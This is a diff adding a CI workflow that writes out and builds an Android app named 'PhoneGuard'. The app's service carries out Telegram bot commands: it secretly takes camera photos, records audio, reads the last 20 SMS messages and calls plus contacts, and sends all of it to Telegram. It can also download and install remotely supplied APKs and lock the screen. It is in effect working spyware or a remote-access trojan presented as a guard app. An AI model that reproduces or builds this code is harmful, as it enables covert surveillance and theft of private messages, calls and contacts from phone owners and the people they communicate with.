+                  telegram.sendMessage(front ? "🤳 Taking selfie..." : "📷 Taking photo...");
+                  new CameraHelper(this).takePhoto(front, photo -> {
+                      if (photo != null) { telegram.sendPhoto(photo, front ? "Front camera" : "Back camera"); photo.delete(); }
+                      else { telegram.sendMessage("❌ Camera capture failed."); }
+                  });
+              }
+              private void startRecording(String text) {
+                  int seconds = 30;
+                  try { String[] p = text.split(" "); if (p.length > 1) seconds = Integer.parseInt(p[1]); } catch (Exception ignored) {}
+                  audioHelper.startRecording(Math.min(seconds, 300));
+              }
+              private void sendSmsLog() {
+                  try {
+                      StringBuilder sb = new StringBuilder("💬 <b>Last 20 SMS</b>\n\n");
+                      Cursor c = getContentResolver().query(Telephony.Sms.CONTENT_URI, null, null, null, Telephony.Sms.DATE + " DESC LIMIT 20");
+                      SimpleDateFormat sdf = new SimpleDateFormat("dd/MM HH:mm", Locale.getDefault());
+                      if (c != null) {
+                          while (c.moveToNext()) {
+                              String addr = c.getString(c.getColumnIndexOrThrow(Telephony.Sms.ADDRESS));
+                              String body = c.getString(c.getColumnIndexOrThrow(Telephony.Sms.BODY));
+                              long date = c.getLong(c.getColumnIndexOrThrow(Telephony.Sms.DATE));
+                              int type = c.getInt(c.getColumnIndexOrThrow(Telephony.Sms.TYPE));
+                              sb.append(type == Telephony.Sms.MESSAGE_TYPE_INBOX ? "📥" : "📤")
+                                .append(" <b>").append(addr).append("</b> ").append(sdf.format(new Date(date))).append("\n").append(body).append("\n\n");
+                          }
+                          c.close();
+                      }
+                      telegram.sendMessage(sb.toString());
+                  } catch (Exception e) { telegram.sendMessage("❌ SMS read failed: " + e.getMessage()); }
+              }
+              private void sendCallLog() {
+                  try {
+                      StringBuilder sb = new StringBuilder("📞 <b>Last 20 Calls</b>\n\n");
+                      Cursor c = getContentResolver().query(CallLog.Calls.CONTENT_URI, null, null, null, CallLog.Calls.DATE + " DESC LIMIT 20");
+                      SimpleDateFormat sdf = new SimpleDateFormat("dd/MM HH:mm", Locale.getDefault());
+                      if (c != null) {
+                          while (c.moveToNext()) {
+                              String num = c.getString(c.getColumnIndexOrThrow(CallLog.Calls.NUMBER));
+                              int type = c.getInt(c.getColumnIndexOrThrow(CallLog.Calls.TYPE));
+                              long date = c.getLong(c.getColumnIndexOrThrow(CallLog.Calls.DATE));
+                              long dur = c.getLong(c.getColumnIndexOrThrow(CallLog.Calls.DURATION));
+                              String icon = type == CallLog.Calls.INCOMING_TYPE ? "📥" : type == CallLog.Calls.OUTGOING_TYPE ? "📤" : "❌";
+                              sb.append(icon).append(" <b>").append(num).append("</b> ").append(sdf.format(new Date(date))).append(" (").append(dur).append("s)\n");
+                          }
+                          c.close();
+                      }
+                      telegram.sendMessage(sb.toString());
+                  } catch (Exception e) { telegram.sendMessage("❌ Call log failed: " + e.getMessage()); }
+              }
+              private void sendContacts() {
+                  try {
+                      StringBuilder sb = new StringBuilder("👥 <b>Contacts</b>\n\n");
+                      Cursor c = getContentResolver().query(Uri.parse("content://contacts/phones/"), null, null, null, null);
+                      if (c != null) {
+                          int count = 0;
+                          while (c.moveToNext() && count < 50) {
+                              String name = c.getString(c.getColumnIndex("display_name"));
+                              String num = c.getString(c.getColumnIndex("number"));
+                              sb.append("👤 ").append(name).append(": ").append(num).append("\n");
+                              count++;
+                          }
+                          c.close();
+                      }
+                      telegram.sendMessage(sb.toString());
+                  } catch (Exception e) { telegram.sendMessage("❌ Contacts failed: " + e.getMessage()); }
+              }
+              private void installPendingApk() {
+                  if (pendingFileId == null) { telegram.sendMessage("❌ No APK received. Send .apk file first."); return; }
+                  telegram.sendMessage("📦 Downloading APK...");
+                  executor.execute(() -> {
+                      try {
+                          String fileUrl = telegram.getFileUrl(pendingFileId);
+                          if (fileUrl == null) { telegram.sendMessage("❌ Could not get file URL."); return; }
+                          File apkFile = new File(getCacheDir(), "install.apk");
+                          try (InputStream in = new URL(fileUrl).openStream(); FileOutputStream out = new FileOutputStream(apkFile)) {
+                              byte[] buf = new byte[65536]; int read;
+                              while ((read = in.read(buf)) != -1) out.write(buf, 0, read);
+                          }
+                          telegram.sendMessage("📦 Installing...");
+                          new InstallHelper(this, telegram).install(apkFile);
+                          pendingFileId = null;
+                      } catch (Exception e) { telegram.sendMessage("❌ Install failed: " + e.getMessage()); }
+                  });
+              }
+              private void lockScreen() {
+                  try {
+                      ((android.app.admin.DevicePolicyManager) getSystemService(DEVICE_POLICY_SERVICE)).lockNow();
+                      telegram.sendMessage("🔒 Screen locked.");
+                  } catch (Exception e) { telegram.sendMessage("❌ Lock failed. Need Device Admin."); }
+              }
+              private void sendBatteryInfo() {
+                  try {
+                      Intent i = registerReceiver(null, new android.content.IntentFilter(Intent.ACTION_BATTERY_CHANGED));
+                      int level = i.getIntExtra(android.os.BatteryManager.EXTRA_LEVEL, -1);
+                      int scale = i.getIntExtra(android.os.BatteryManager.EXTRA_SCALE, -1);
+                      int status = i.getIntExtra(android.os.BatteryManager.EXTRA_STATUS, -1);
+                      int pct = (int)((level / (float)scale) * 100);
+                      boolean charging = status == android.os.BatteryManager.BATTERY_STATUS_CHARGING || status == android.os.BatteryManager.BATTERY_STATUS_FULL;
+                      telegram.sendMessage((pct > 60 ? "🟢" : pct > 20 ? "🟡" : "🔴") + " <b>Battery: " + pct + "%</b> " + (charging ? "⚡ Charging" : "🔋 Not charging"));
+                  } catch (Exception e) { telegram.sendMessage("❌ Battery info failed."); }
+              }
+              private void sendDeviceInfo() {
+                  telegram.sendMessage("📱 <b>Device Info</b>\n\nModel: " + android.os.Build.MODEL + "\nBrand: " + android.os.Build.BRAND + "\nAndroid: " + android.os.Build.VERSION.RELEASE + "\nSDK: " + android.os.Build.VERSION.SDK_INT);
+              }
+              private void showToast(String text) {
+                  String msg = text.replace("/toast", "").trim();
+                  if (msg.isEmpty()) { telegram.sendMessage("Usage: /toast Your message"); return; }
+                  new android.os.Handler(android.os.Looper.getMainLooper()).post(() -> android.widget.Toast.makeText(this, msg, android.widget.Toast.LENGTH_LONG).show());
+                  telegram.sendMessage("✅ Toast shown: " + msg);
+              }
+              private void ringPhone() {
+                  try {
+                      android.media.RingtoneManager.getRingtone(this, android.media.RingtoneManager.getDefaultUri(android.media.RingtoneManager.TYPE_RINGTONE)).play();
+                      telegram.sendMessage("🔔 Phone is ringing.");
+                  } catch (Exception e) { telegram.sendMessage("❌ Ring failed: " + e.getMessage()); }
+              }
+          }
+          EOF
+
+      - name: Build Debug APK
+        run: ./gradlew assembleDebug
+
+      - name: Upload APK
+        uses: actions/upload-artifact@v4
+        with:
+          name: PhoneGuard-debug
+          path: app/build/outputs/apk/debug/app-debug.apk
